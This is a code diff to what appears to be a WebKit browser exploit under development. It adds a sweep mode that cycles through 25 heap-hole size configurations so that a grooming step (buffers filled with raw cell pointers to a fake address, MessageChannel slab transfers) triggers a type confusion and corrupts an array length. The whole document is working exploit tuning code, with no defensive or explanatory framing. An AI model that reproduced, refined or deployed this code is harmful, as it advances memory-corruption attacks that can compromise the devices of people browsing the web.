@@ -152,6 +152,47 @@ const GUARD_SIZE = _g("guard", HX_MEM ? HX_MEM.guard : 0x90000);
 const PREDECESSOR_SIZE = _g("pred", HX_MEM ? HX_MEM.pred : 0x80000);
 const FINAL_HOLE_SIZE = _g("final", HX_MEM ? HX_MEM.final : 0x80000);
 
+const SWEEP_MODE = _g("sweep", 0) === 1;
+
+// 25 hole-size configs — sweep bfly, early, final, pred independently.
+// Activated per-attempt when g=sweep:1 is in the URL.
+// Goal: find the config where arrlen !== 65536 (SSV confusion fires on 14.04).
+const SWEEP_HOLE_CONFIGS = [
+  { bfly: 0x060000, early: 0x060000, final: 0x080010 }, // 0: baseline (run50)
+  { bfly: 0x040000, early: 0x060000, final: 0x080010 }, // 1
+  { bfly: 0x020000, early: 0x060000, final: 0x080010 }, // 2
+  { bfly: 0x080000, early: 0x060000, final: 0x080010 }, // 3
+  { bfly: 0x100000, early: 0x060000, final: 0x080010 }, // 4
+  { bfly: 0x200000, early: 0x060000, final: 0x080010 }, // 5
+  { bfly: 0x300000, early: 0x060000, final: 0x080010 }, // 6
+  { bfly: 0x400000, early: 0x060000, final: 0x080010 }, // 7
+  { bfly: 0x060000, early: 0x040000, final: 0x080010 }, // 8
+  { bfly: 0x060000, early: 0x100000, final: 0x080010 }, // 9
+  { bfly: 0x060000, early: 0x200000, final: 0x080010 }, // 10
+  { bfly: 0x060000, early: 0x060000, final: 0x040000 }, // 11
+  { bfly: 0x060000, early: 0x060000, final: 0x100000 }, // 12
+  { bfly: 0x060000, early: 0x060000, final: 0x200000 }, // 13
+  { bfly: 0x060000, early: 0x060000, final: 0x400000 }, // 14
+  { bfly: 0x080000, early: 0x080000, final: 0x100000 }, // 15
+  { bfly: 0x100000, early: 0x100000, final: 0x100000 }, // 16
+  { bfly: 0x200000, early: 0x100000, final: 0x200000 }, // 17
+  { bfly: 0x040000, early: 0x040000, final: 0x040000 }, // 18
+  { bfly: 0x020000, early: 0x020000, final: 0x020000 }, // 19
+  { bfly: 0x010000, early: 0x010000, final: 0x020000 }, // 20
+  { bfly: 0x500000, early: 0x200000, final: 0x400000 }, // 21
+  { bfly: 0x800000, early: 0x400000, final: 0x800000 }, // 22
+  { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x100000 }, // 23
+  { bfly: 0x060000, early: 0x060000, final: 0x080010, pred: 0x200000 }, // 24
+];
+
+let sweepConfigIndex = 0;
+
+function getSweepConfig() {
+  const idx = (attemptNumber - 1) % SWEEP_HOLE_CONFIGS.length;
+  sweepConfigIndex = idx;
+  return SWEEP_HOLE_CONFIGS[idx];
+}
+
 const CAPTURE_DELAY_MS = _g("cap", 50);
 const COMPOSE_DELAY_MS = _g("comp", 100);
 
@@ -932,7 +973,7 @@ function loadHistoryCritical() {
       // Embed fake-low32 and ctrl in compositionSubReason so they appear in
       // the AUTO-RETRY-SCHEDULED line (display filter hides GROOM-EXPECT emit).
       // fake-low32 = what arrlen should be if groom fires; ctrl=-64000 = large bfly.
-      compositionSubReason = "fake=" + fakeLow32 + "/ctrl=" + ctrl + "/gc=" + (typeof window.gc === "function");
+      compositionSubReason = "fake=" + fakeLow32 + "/ctrl=" + ctrl + "/gc=" + (typeof window.gc === "function") + (SWEEP_MODE ? "/sw=" + sweepConfigIndex : "");
       retrySafe = true;
       compositionState = 2;
       return;
@@ -1231,6 +1272,14 @@ function runGroomAndLoad() {
   try {
     emit("SSV-GROOM-ENTER", `n=${DRAIN_COUNT}`);
 
+    const swCfg = SWEEP_MODE ? getSweepConfig() : null;
+    const bflySz  = swCfg ? swCfg.bfly  : BUTTERFLY_HOLE_SIZE;
+    const earlySz = swCfg ? swCfg.early : EARLY_HOLE_SIZE;
+    const finalSz = swCfg ? swCfg.final : FINAL_HOLE_SIZE;
+    const predSz  = (swCfg && swCfg.pred) ? swCfg.pred : PREDECESSOR_SIZE;
+    if (swCfg) emit("SWEEP-CONFIG",
+      `idx=${sweepConfigIndex}-bfly=${hex(bflySz)}-early=${hex(earlySz)}-final=${hex(finalSz)}-pred=${hex(predSz)}`);
+
     const channel = new MessageChannel();
     // run50: close port2 (receiver) only — port1 must stay open so postMessage
     // actually processes transferables. If port1 is closed, WebKit returns early
@@ -1244,13 +1293,13 @@ function runGroomAndLoad() {
     channel.port1.postMessage(0, [slab]);
     slab = null;
 
-    const butterflyHole1 = buffer(BUTTERFLY_HOLE_SIZE);
-    const butterflyHole2 = buffer(BUTTERFLY_HOLE_SIZE);
+    const butterflyHole1 = buffer(bflySz);
+    const butterflyHole2 = buffer(bflySz);
     const separator = buffer(SEPARATOR_SIZE);
-    const earlyHole = buffer(EARLY_HOLE_SIZE);
+    const earlyHole = buffer(earlySz);
     const guard = buffer(GUARD_SIZE);
-    const predecessor = buffer(PREDECESSOR_SIZE);
-    const finalHole = buffer(FINAL_HOLE_SIZE);
+    const predecessor = buffer(predSz);
+    const finalHole = buffer(finalSz);
 
     fillRawCellPointers(predecessor, fakeAddress);
     keepAlive[keepIndex++] = separator;
@@ -1258,7 +1307,7 @@ function runGroomAndLoad() {
     keepAlive[keepIndex++] = predecessor;
     emit(
       "PREDECESSOR-FILLED",
-      `qwords=${PREDECESSOR_SIZE / 8}` + `-fake=${hex(fakeAddress)}`,
+      `qwords=${predSz / 8}` + `-fake=${hex(fakeAddress)}`,
     );
 
     criticalBarrier(fakeAddress, targetAddress);
